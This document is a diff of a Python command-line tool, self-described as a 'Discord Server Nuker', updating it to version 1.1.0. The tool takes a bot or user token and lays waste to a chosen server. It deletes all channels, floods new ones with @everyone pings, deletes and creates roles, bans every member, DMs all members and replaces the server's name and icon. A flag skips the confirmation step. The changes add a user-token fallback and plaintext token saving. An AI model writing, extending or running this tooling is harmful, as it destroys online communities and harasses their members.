@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-WUKE v1.0.0 - Discord Server Nuker (CLI)
+WUKE v1.1.0 - Discord Server Nuker (CLI)
 
 AS IS, no warranty. The author is NOT responsible for any nuked server.
 """
@@ -23,7 +23,7 @@ except ImportError:
     print("missing dependency. run: pip install aiohttp")
     sys.exit(1)
 
-VERSION = "1.0.0"
+VERSION = "1.1.0"
 API = "https://discord.com/api/v10"
 UA = "WUKE/" + VERSION
 REPO = "https://github.com/whitigerxgaming-design/WUKE"
@@ -62,6 +62,10 @@ def c(t, col):
     return "{}{}{}".format(col, t, X)
 
 
+def p(t=""):
+    print(t, flush=True)
+
+
 def hr(n=66):
     return c("-" * n, DR)
 
@@ -82,19 +86,33 @@ def ram_gb():
 
 def header():
     clear()
-    print(c(BANNER, R))
-    print(c(" WUKE v{} - AS IS, no warranty. Author not responsible for any server.".format(VERSION), W))
-    print(c(" " + REPO, M))
-    print(c(" The author is NOT responsible for anything you nuke.", M))
-    print()
-    print(c(" This box: {} core(s), {} GB RAM, {} {}".format(
+    p(c(BANNER, R))
+    p(c(" WUKE v{} - AS IS, no warranty. Author not responsible for any server.".format(VERSION), W))
+    p(c(" " + REPO, M))
+    p(c(" The author is NOT responsible for anything you nuke.", M))
+    p()
+    p(c(" This box: {} core(s), {} GB RAM, {} {}".format(
         os.cpu_count(), ram_gb(), platform.system(), platform.machine()), W))
-    print()
+    p()
+
+
+def box(title, *lines):
+    width = 64
+    p(c("  +" + "-" * width + "+", R))
+    p(c("  | ", R) + c(title.ljust(width - 1), W) + c("|", R))
+    for ln in lines:
+        p(c("  | ", R) + c(ln.ljust(width - 1), M) + c("|", R))
+    p(c("  +" + "-" * width + "+", R))
+    p()
 
 
 def ask(label, default=None):
     suffix = c(" [{}]".format(default), M) if default is not None else ""
-    v = input("  " + c("> ", R) + c(label, W) + suffix + " ").strip()
+    try:
+        v = input("  " + c("> ", R) + c(label, W) + suffix + c(" ", W))
+    except EOFError:
+        return ""
+    v = v.strip()
     return v if v else ("" if default is None else str(default))
 
 
@@ -104,28 +122,28 @@ def ask_int(label, default, lo=0, hi=500):
         try:
             n = int(v)
         except ValueError:
-            print(c("    not a number", R))
+            p(c("    not a number", R))
             continue
         if n < lo or n > hi:
-            print(c("    must be between {} and {}".format(lo, hi), R))
+            p(c("    must be between {} and {}".format(lo, hi), R))
             continue
         return n
 
 
 def ok(msg):
-    print("  " + c("[+]", G) + " " + msg)
+    p("  " + c("[+]", G) + " " + msg)
 
 
 def err(msg):
-    print("  " + c("[!]", R) + " " + msg)
+    p("  " + c("[!]", R) + " " + msg)
 
 
 def note(msg):
-    print("  " + c("[*]", Y) + " " + msg)
+    p("  " + c("[*]", Y) + " " + msg)
 
 
 def confirm(word="NUKE"):
-    print()
+    p()
     v = input("  " + c("type {} to confirm > ".format(word), R)).strip()
     return v.upper() == word.upper()
 
@@ -134,19 +152,28 @@ def rand_name(n=8):
     return "".join(random.choice(string.ascii_lowercase + string.digits) for _ in range(n))
 
 
+def sanitize_token(raw):
+    t = raw.strip().strip('"').strip("'").replace("\n", "").replace("\r", "")
+    for pre in ("Bot ", "bot ", "BOT ", "Bearer ", "bearer "):
+        if t.startswith(pre):
+            t = t[len(pre):]
+    return t.strip()
+
+
 # ----------------------------------------------------------------------------
 # REST
 # ----------------------------------------------------------------------------
 
 class DiscordAPI:
-    def __init__(self, token):
+    def __init__(self, token, prefix="Bot "):
         self.token = token
+        self.prefix = prefix
         self.session = None
 
     async def open(self):
         self.session = aiohttp.ClientSession(
             headers={
-                "Authorization": "Bot " + self.token,
+                "Authorization": self.prefix + self.token,
                 "User-Agent": UA,
                 "Content-Type": "application/json",
             },
@@ -190,7 +217,7 @@ class DiscordAPI:
 
     async def me(self):
         st, data = await self.req("GET", "/users/@me")
-        return data if st == 200 else None
+        return data if st == 200 and isinstance(data, dict) else None
 
     async def guilds(self):
         st, data = await self.req("GET", "/users/@me/guilds")
@@ -217,6 +244,56 @@ class DiscordAPI:
             if len(data) < 1000:
                 break
         return out
+
+
+# ----------------------------------------------------------------------------
+# login
+# ----------------------------------------------------------------------------
+
+async def login(prefill=None):
+    """Locked token loop. Returns (api, me) or (None, None)."""
+    header()
+    box(
+        "BOT TOKEN REQUIRED",
+        "paste the token of the bot you want to use",
+        "Developer Portal -> your app -> Bot -> Reset Token",
+        "",
+        "q = quit",
+    )
+    attempt = 0
+    while True:
+        token = sanitize_token(prefill or ask("bot token"))
+        prefill = None
+        if token.lower() in ("q", "quit", "exit"):
+            return None, None
+        if not token:
+            err("empty")
+            continue
+
+        p("  " + c("validating...", M))
+        api = DiscordAPI(token)
+        await api.open()
+        me = await api.me()
+
+        if me is None:
+            # user token (no "Bot " prefix) fallback
+            await api.close()
+            api = DiscordAPI(token, prefix="")
+            await api.open()
+            me = await api.me()
+            if me is None:
+                await api.close()
+                attempt += 1
+                err("token rejected (401).")
+                p(c("      - did you reset the token? then the old one is dead", M))
+                p(c("      - copy the WHOLE string, no spaces, no 'Bot ' prefix", M))
+                p(c("      - make sure it is a BOT token, not a client secret", M))
+                p()
+                continue
+
+        kind = "bot" if api.prefix == "Bot " else "user"
+        ok("logged in as {} ({}) [{} token]".format(me.get("username"), me.get("id"), kind))
+        return api, me
 
 
 # ----------------------------------------------------------------------------
@@ -254,13 +331,12 @@ class Nuke:
         self.gid = guild["id"]
         self.hdr = {"X-Audit-Log-Reason": cfg["reason"][:500]}
         self.stats = {}
+        self.created = []
         self.t0 = time.time()
 
-    # -- logging ------------------------------------------------------------
     def bump(self, key, n=1):
         self.stats[key] = self.stats.get(key, 0) + n
 
-    # -- steps --------------------------------------------------------------
     async def step_channels_delete(self):
         st, chans = await self.api.req("GET", "/guilds/{}/channels".format(self.gid))
         if st != 200 or not isinstance(chans, list):
@@ -286,7 +362,6 @@ class Nuke:
             return
         sem = asyncio.Semaphore(5)
         base = self.cfg["channel_name"].lower().replace(" ", "-")[:80] or "wuke"
-        made = []
 
         async def one(i):
             async with sem:
@@ -298,20 +373,20 @@ class Nuke:
                 )
                 if s in (200, 201) and isinstance(d, dict):
                     self.bump("channels created")
-                    made.append(d["id"])
+                    self.created.append(d["id"])
                 else:
                     self.bump("channel errors")
 
         note("creating {} channel(s)...".format(n))
         await asyncio.gather(*[one(i + 1) for i in range(n)])
         ok("channels created: {}".format(self.stats.get("channels created", 0)))
-        self.created = made
 
     async def step_ping(self):
-        chans = getattr(self, "created", None)
-        if chans is None:
-            st, chans = await self.api.req("GET", "/guilds/{}/channels".format(self.gid))
-            chans = [ch["id"] for ch in chans] if st == 200 and isinstance(chans, list) else []
+        chans = list(self.created)
+        if not chans:
+            st, data = await self.api.req("GET", "/guilds/{}/channels".format(self.gid))
+            if st == 200 and isinstance(data, list):
+                chans = [ch["id"] for ch in data]
         per = self.cfg["ping_count"]
         if not chans or per <= 0:
             return
@@ -335,26 +410,27 @@ class Nuke:
         ok("messages sent: {}".format(self.stats.get("messages sent", 0)))
 
     async def step_roles(self):
-        st, roles = await self.api.req("GET", "/guilds/{}/roles".format(self.gid))
-        if st == 200 and isinstance(roles, list):
-            sem = asyncio.Semaphore(4)
+        if self.cfg["delete_roles"]:
+            st, roles = await self.api.req("GET", "/guilds/{}/roles".format(self.gid))
+            if st == 200 and isinstance(roles, list):
+                sem = asyncio.Semaphore(4)
 
-            async def kill(r):
-                if r["id"] == self.gid or r.get("managed"):
-                    return
-                async with sem:
-                    s, _ = await self.api.req(
-                        "DELETE", "/guilds/{}/roles/{}".format(self.gid, r["id"]),
-                        extra_headers=self.hdr,
-                    )
-                    if s in (200, 204):
-                        self.bump("roles deleted")
+                async def kill(r):
+                    if r["id"] == self.gid or r.get("managed"):
+                        return
+                    async with sem:
+                        s, _ = await self.api.req(
+                            "DELETE", "/guilds/{}/roles/{}".format(self.gid, r["id"]),
+                            extra_headers=self.hdr,
+                        )
+                        if s in (200, 204):
+                            self.bump("roles deleted")
 
-            note("deleting roles...")
-            await asyncio.gather(*[kill(r) for r in roles])
-            ok("roles deleted: {}".format(self.stats.get("roles deleted", 0)))
+                note("deleting roles...")
+                await asyncio.gather(*[kill(r) for r in roles])
+                ok("roles deleted: {}".format(self.stats.get("roles deleted", 0)))
 
-        n = self.cfg["role_count"]
+        n = self.cfg["role_count"] if self.cfg["create_roles"] else 0
         if n <= 0:
             return
         sem = asyncio.Semaphore(4)
@@ -416,7 +492,7 @@ class Nuke:
                 else:
                     self.bump("ban errors")
 
-        note("banning {} member(s) (this is the slow part)...".format(len(mem)))
+        note("banning {} member(s) (slow on purpose)...".format(len(mem)))
         await asyncio.gather(*[one(m) for m in mem])
         ok("members banned: {}".format(self.stats.get("members banned", 0)))
 
@@ -502,12 +578,11 @@ class Nuke:
         else:
             err("could not change server identity")
 
-    # -- driver -------------------------------------------------------------
     async def run(self):
-        print()
-        print(hr())
-        print(" " + c("NUKE", R) + c(" -> " + self.g["name"], W))
-        print(hr())
+        p()
+        p(hr())
+        p(" " + c("NUKE", R) + c(" -> " + self.g["name"], W))
+        p(hr())
         if self.cfg["wipe_channels"]:
             await self.step_channels_delete()
         if self.cfg["create_channels"]:
@@ -526,12 +601,12 @@ class Nuke:
             await self.step_meta()
 
         took = round(time.time() - self.t0, 1)
-        print()
-        print(hr())
-        print(" " + c("DONE", G) + c(" in {}s".format(took), M))
+        p()
+        p(hr())
+        p(" " + c("DONE", G) + c(" in {}s".format(took), M))
         for k, v in self.stats.items():
-            print("   {:<18} {}".format(k, v))
-        print(hr())
+            p("   {:<18} {}".format(k, v))
+        p(hr())
 
 
 # ----------------------------------------------------------------------------
@@ -540,18 +615,18 @@ class Nuke:
 
 def toggle_row(i, label, value, extra=""):
     state = c("ON ", G) if value else c("OFF", M)
-    print("  {}) [{}] {}{}".format(i, state, label, ("  " + c(extra, M)) if extra else ""))
+    p("  {}) [{}] {}{}".format(i, state, label, ("  " + c(extra, M)) if extra else ""))
 
 
 def config_screen(guild, cfg, members):
     while True:
         header()
-        print(" " + c("TARGET", M) + "  " + c(guild["name"], W) + c("  ({})".format(guild["id"]), M))
-        print(" " + c("members", M) + " " + c(str(members), Y) + "   " + c("~" + str(len(guild["name"])), M))
-        print()
-        print(hr())
-        print(" " + c("WHAT DO YOU WANT TO DO?", W))
-        print(hr())
+        p(" " + c("TARGET", M) + "  " + c(guild["name"], W) + c("  ({})".format(guild["id"]), M))
+        p(" " + c("members", M) + " " + c(str(members), Y))
+        p()
+        p(hr())
+        p(" " + c("WHAT DO YOU WANT TO DO?", W))
+        p(hr())
         toggle_row(1, "delete all channels", cfg["wipe_channels"])
         toggle_row(2, "create channels", cfg["create_channels"], "count: " + str(cfg["channel_count"]))
         toggle_row(3, "spam @everyone", cfg["ping_count"] > 0, "per channel: " + str(cfg["ping_count"]))
@@ -562,10 +637,10 @@ def config_screen(guild, cfg, members):
         toggle_row(8, "DM every member", cfg["dm_members"])
         toggle_row(9, "change server icon", cfg["change_icon"], cfg["icon_src"] or "no source")
         toggle_row(10, "change server name", cfg["change_name"], cfg["name_text"] or "-")
-        print()
-        print("  " + c("e", R) + ") edit values      " + c("r", R) + ") reset      " +
-              c("b", R) + ") back      " + c("s", R) + ") " + c("START", G))
-        print()
+        p()
+        p("  " + c("e", R) + ") edit values      " + c("r", R) + ") reset      " +
+          c("b", R) + ") back      " + c("s", R) + ") " + c("START", G))
+        p()
         ch = ask("choice").lower()
 
         if ch == "s":
@@ -605,8 +680,8 @@ def config_screen(guild, cfg, members):
 
 def edit_screen(cfg):
     header()
-    print(" " + c("EDIT VALUES", W) + c("  (empty = keep)", M))
-    print(hr())
+    p(" " + c("EDIT VALUES", W) + c("  (empty = keep)", M))
+    p(hr())
     cfg["channel_count"] = ask_int("channels to create", cfg["channel_count"], 0, 500)
     cfg["channel_name"] = ask("channel name", cfg["channel_name"]) or "wuke"
     cfg["ping_count"] = ask_int("pings per channel", cfg["ping_count"], 0, 200)
@@ -619,17 +694,17 @@ def edit_screen(cfg):
     cfg["reason"] = ask("audit log reason", cfg["reason"]) or "WUKE"
 
 
-async def select_screen(api, guilds, counts):
+def select_screen(guilds, counts):
     header()
-    print(" " + c("BOT IS IN {} SERVER(S)".format(len(guilds)), W))
-    print(hr())
+    p(" " + c("BOT IS IN {} SERVER(S)".format(len(guilds)), W))
+    p(hr())
     for i, g in enumerate(guilds, 1):
-        print("  {}) {:<40} {}  {}".format(
-            c(str(i), R), g["name"][:40], c(g["id"], M),
+        p("  {}) {:<38} {}  {}".format(
+            c(str(i), R), g["name"][:38], c(g["id"], M),
             c(str(counts.get(g["id"], "?")) + " members", Y)))
-    print(hr())
-    print("  " + c("a", R) + ") all      " + c("q", R) + ") quit")
-    print()
+    p(hr())
+    p("  " + c("a", R) + ") all      " + c("q", R) + ") quit")
+    p()
     raw = ask("number(s), comma separated")
     if raw.lower() == "q":
         return []
@@ -642,44 +717,39 @@ async def select_screen(api, guilds, counts):
     return picked
 
 
-def resolve_token(args):
-    if args.token:
-        return args.token.strip()
-    if os.environ.get("WUKE_TOKEN"):
-        return os.environ["WUKE_TOKEN"].strip()
-    for path in ("token.txt", os.path.join(os.path.dirname(os.path.abspath(__file__)), "token.txt")):
-        if os.path.isfile(path):
-            with open(path) as f:
-                t = f.read().strip()
-            if t:
-                return t
-    print(" " + c("Paste the bot token (it is not stored anywhere).", W))
-    return ask("token").strip()
-
+# ----------------------------------------------------------------------------
+# main
+# ----------------------------------------------------------------------------
 
 async def app(args):
     header()
-    token = resolve_token(args)
-    if not token:
-        err("no token given")
+
+    prefill = args.token or os.environ.get("WUKE_TOKEN")
+    if not prefill and os.path.isfile("token.txt"):
+        with open("token.txt") as f:
+            prefill = f.read().strip() or None
+
+    api, me = await login(prefill)
+    if not api:
         return
 
-    api = DiscordAPI(token)
-    await api.open()
-    try:
-        me = await api.me()
-        if not me:
-            err("token is invalid (or the bot is dead)")
-            return
-        ok("logged in as {} ({})".format(me["username"], me["id"]))
-        if args.yes:
-            note("auto-confirm enabled")
+    if not prefill:
+        p()
+        if ask("save token to token.txt? (y/N)", "n").lower() == "y":
+            with open("token.txt", "w") as f:
+                f.write(api.token)
+            ok("saved to token.txt")
 
+    p()
+    input("  " + c("enter to open the server list", M))
+
+    try:
         while True:
             guilds = await api.guilds()
             if not guilds:
                 err("bot is in no servers")
                 return
+
             counts = {}
             sem = asyncio.Semaphore(6)
 
@@ -689,34 +759,33 @@ async def app(args):
 
             await asyncio.gather(*[grab(g) for g in guilds])
 
-            picked = await select_screen(api, guilds, counts)
+            picked = select_screen(guilds, counts)
             if not picked:
                 return
 
             for guild in picked:
                 cfg = json.loads(json.dumps(DEFAULT_CFG))
-                members = counts.get(guild["id"], 0)
-                if not await config_screen(guild, cfg, members):
+                if not await config_screen(guild, cfg, counts.get(guild["id"], 0)):
                     break
-                print()
+                p()
                 if not args.yes and not confirm():
                     note("skipped")
                     continue
                 await Nuke(api, guild, cfg).run()
-                print()
+                p()
                 input("  " + c("enter to continue", M))
     except KeyboardInterrupt:
-        print("\n" + c("  aborted", R))
+        p("\n" + c("  aborted", R))
     finally:
         await api.close()
 
 
 def main():
-    p = argparse.ArgumentParser(description="WUKE - Discord Server Nuker")
-    p.add_argument("-t", "--token", help="bot token")
-    p.add_argument("-y", "--yes", action="store_true", help="skip the NUKE confirmation")
-    p.add_argument("-v", "--version", action="version", version="WUKE " + VERSION)
-    args = p.parse_args()
+    ap = argparse.ArgumentParser(description="WUKE - Discord Server Nuker")
+    ap.add_argument("-t", "--token", help="bot token")
+    ap.add_argument("-y", "--yes", action="store_true", help="skip the NUKE confirmation")
+    ap.add_argument("-v", "--version", action="version", version="WUKE " + VERSION)
+    args = ap.parse_args()
     try:
         asyncio.run(app(args))
     except KeyboardInterrupt:
